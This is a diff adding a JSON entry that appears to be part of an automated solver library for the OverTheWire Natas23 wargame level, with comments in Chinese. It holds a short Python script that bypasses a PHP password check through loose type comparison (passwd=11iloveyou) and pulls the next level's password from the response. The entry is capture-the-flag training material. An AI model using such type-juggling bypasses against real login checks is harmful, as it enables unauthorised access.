@@ -1,0 +1,7 @@
+{
+  "id": "natas-passwd-iloveyou-exec",
+  "title": "Natas23：passwd=11iloveyou 绕过 strstr(iloveyou) && >10",
+  "purpose": "natas23 的 passwd 需同时含子串 iloveyou 且数值 >10；11iloveyou 同时满足。",
+  "code": "# NATAS_PASSWD_ILOVEYOU_EXEC: passwd 需含 iloveyou 且 >10；用 11iloveyou 绕过 strstr+数字比较\nimport base64\nimport re\nimport requests\n\nBASE = \"__BASE__\"\nUSER = \"__USER__\"\nPASSWORD = \"__PASSWORD__\"\n\nsession = requests.Session()\nsession.headers.update({\n    \"Authorization\": \"Basic \" + base64.b64encode(f\"{USER}:{PASSWORD}\".encode()).decode()\n})\n\nresp = session.get(BASE + \"?passwd=11iloveyou\", timeout=10)\nprint(\"RESULT:\", re.findall(r\"[A-Za-z0-9]{32}\", resp.text), flush=True)\nprint(resp.text, flush=True)\n",
+  "note": "只对 natas23 模式、源码出现 strstr/iloveyou 时执行一次。"
+}
